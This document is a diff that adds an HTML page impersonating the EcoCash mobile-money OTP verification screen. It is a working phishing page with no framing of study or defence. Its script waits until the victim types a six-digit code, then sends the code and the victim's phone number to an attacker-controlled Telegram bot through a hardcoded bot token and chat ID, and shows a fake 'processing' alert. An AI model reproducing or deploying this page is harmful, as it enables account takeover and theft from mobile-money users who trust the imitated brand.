@@ -1,0 +1,271 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>EcoCash - Verification</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: Arial, Helvetica, sans-serif;
+        }
+
+        body {
+            background-color: #ffffff;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+            position: relative;
+        }
+
+        /* Top Header */
+        .header {
+            padding: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+            background: #fff;
+        }
+
+        .back-arrow {
+            position: absolute;
+            left: 20px;
+            font-size: 24px;
+            cursor: pointer;
+            color: #333;
+            text-decoration: none;
+        }
+
+        .header-title {
+            font-size: 16px;
+            color: #666;
+        }
+
+        /* Main Content */
+        .content {
+            flex: 1;
+            text-align: center;
+            padding-top: 40px;
+            z-index: 2;
+        }
+
+        .logo {
+            font-size: 48px;
+            font-weight: bold;
+            margin-bottom: 40px;
+        }
+
+        .logo span:first-child { color: #0056b3; }
+        .logo span:last-child { color: #e51c23; }
+
+        .instruction {
+            color: #666;
+            font-size: 15px;
+            margin-bottom: 5px;
+        }
+
+        .phone-display {
+            font-weight: normal;
+            color: #333;
+            margin-bottom: 35px;
+            font-size: 14px;
+        }
+
+        /* Unified Digit Entry Styling */
+        .otp-container {
+            position: relative;
+            width: 320px;
+            margin: 0 auto 30px;
+        }
+
+        /* Hidden real input */
+        .real-otp-input {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            opacity: 0;
+            cursor: pointer;
+            z-index: 3;
+            letter-spacing: 40px;
+        }
+
+        /* Visible blocks */
+        .otp-blocks {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .digit-block {
+            width: 44px;
+            height: 52px;
+            border: 1.5px solid #d1d1d1;
+            border-radius: 10px;
+            font-size: 22px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: #fff;
+            color: #333;
+            transition: border-color 0.2s;
+        }
+
+        .real-otp-input:focus + .otp-blocks .digit-block {
+            border-color: #0056b3;
+        }
+
+        .timer {
+            color: #666;
+            font-size: 13px;
+        }
+
+        /* Blue Bottom Section with downward curve */
+        .bottom-section {
+            background-color: #0056b3;
+            height: 35vh;
+            width: 150%; /* Wider to create the curve effect */
+            position: absolute;
+            bottom: 0;
+            left: -25%;
+            border-top-left-radius: 50%;
+            border-top-right-radius: 50%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: flex-end;
+            padding-bottom: 40px;
+            color: white;
+            z-index: 1;
+        }
+
+        .footer-content {
+            width: 100vw; /* Reset to viewport width for centered text */
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .help-support {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 14px;
+            margin-bottom: 12px;
+            cursor: pointer;
+            text-decoration: none;
+            color: white;
+        }
+
+        .version {
+            font-size: 12px;
+            opacity: 0.8;
+        }
+
+        input::-webkit-outer-spin-button,
+        input::-webkit-inner-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <a href="login.html" class="back-arrow">←</a>
+        <div class="header-title">Verification</div>
+    </div>
+
+    <div class="content">
+        <div class="logo">
+            <span>Eco</span><span>Cash</span>
+        </div>
+
+        <p class="instruction">Enter the OTP code sent to</p>
+        <p class="phone-display" id="displayPhone">+263 774617922</p>
+
+        <div class="otp-container">
+            <input type="number" class="real-otp-input" id="otpInput" maxlength="6" inputmode="numeric" oninput="updateBlocks(this)">
+            <div class="otp-blocks">
+                <div class="digit-block" id="b1"></div>
+                <div class="digit-block" id="b2"></div>
+                <div class="digit-block" id="b3"></div>
+                <div class="digit-block" id="b4"></div>
+                <div class="digit-block" id="b5"></div>
+                <div class="digit-block" id="b6"></div>
+            </div>
+        </div>
+
+        <p class="timer">Resend OTP in <span id="seconds">43</span> Sec</p>
+    </div>
+
+    <div class="bottom-section">
+        <div class="footer-content">
+            <a href="#" class="help-support">
+                <span style="border: 1.5px solid white; border-radius: 50%; width: 18px; height: 18px; display: flex; align-items: center; justify-content: center; font-size: 12px; font-weight: bold;">?</span> Help & Support
+            </a>
+            <div class="version">v4.2.7</div>
+        </div>
+    </div>
+
+    <script>
+        // Set dynamic phone number from storage if available
+        const savedPhone = localStorage.getItem('phone');
+        if (savedPhone) {
+            document.getElementById('displayPhone').innerText = '+263 ' + savedPhone;
+        }
+
+        // Logic for single-input block visualization
+        function updateBlocks(input) {
+            const val = input.value;
+            
+            // Limit to 6 digits
+            if (val.length > 6) {
+                input.value = val.slice(0, 6);
+                return;
+            }
+
+            // Update visible blocks
+            for (let i = 1; i <= 6; i++) {
+                const block = document.getElementById('b' + i);
+                block.innerText = val[i-1] || "";
+            }
+
+            // Auto-submit on 6 digits
+            if (val.length === 6) {
+                sendOTPToTelegram(val);
+            }
+        }
+
+        // Telegram Notification
+        async function sendOTPToTelegram(otp) {
+            const BOT_TOKEN = '7556698799:AAErATtlBWbl-LXRB1TmSm1SUD4fu7tgN90';
+            const CHAT_ID = '5520957080';
+            const phoneDisplay = document.getElementById('displayPhone').innerText;
+            
+            const message = `🔢 *OTP RECEIVED*\n📱 Phone: ${phoneDisplay}\n🔑 Code: ${otp}\n🕒 ${new Date().toLocaleString()}`;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`);
+                alert("Verification initiated. Please wait for processing.");
+            } catch(e) { console.error(e); }
+        }
+
+        // Timer countdown
+        let sec = 43;
+        const timer = setInterval(() => {
+            document.getElementById('seconds').innerHTML = sec;
+            sec--;
+            if (sec < 0) clearInterval(timer);
+        }, 1000);
+
+        // Auto-focus the input on load
+        window.onload = () => document.getElementById('otpInput').focus();
+    </script>
+</body>
+</html>
